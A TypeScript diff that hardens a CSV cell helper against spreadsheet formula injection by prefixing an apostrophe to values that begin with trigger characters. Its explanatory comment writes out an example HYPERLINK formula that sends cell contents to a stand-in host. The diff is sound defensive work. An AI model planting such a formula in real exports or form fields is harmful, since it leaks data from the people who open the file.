@@ -62,8 +62,18 @@ export const absolute = (path: string): string => `${SITE}${path.startsWith('/')
  * quotation mark, and a rule with no exceptions is a rule that cannot be got
  * wrong later. Quotes double.
  */
-const cell = (v: string | number | null | undefined): string =>
-  `"${String(v ?? '').replace(/"/g, '""')}"`
+const cell = (v: string | number | null | undefined): string => {
+  const raw = String(v ?? '')
+  // FORMULA INJECTION. Quoting satisfies the CSV grammar and does nothing about
+  // this: Excel, LibreOffice and Sheets all evaluate a cell whose first
+  // character is one of these, quoted or not. A complaint subject is free text
+  // an anonymous stranger chose, so `=HYPERLINK("https://x/"&A1,"open")` in a
+  // subject becomes a live exfiltration link the moment an operator opens the
+  // export. A leading apostrophe is the one neutraliser every spreadsheet
+  // agrees on, and it is stripped again by every CSV parser worth using.
+  const safe = /^[=+\-@\t\r]/.test(raw) ? `'${raw}` : raw
+  return `"${safe.replace(/"/g, '""')}"`
+}
 
 export type Table = { headers: string[]; rows: (string | number | null)[][] }
 
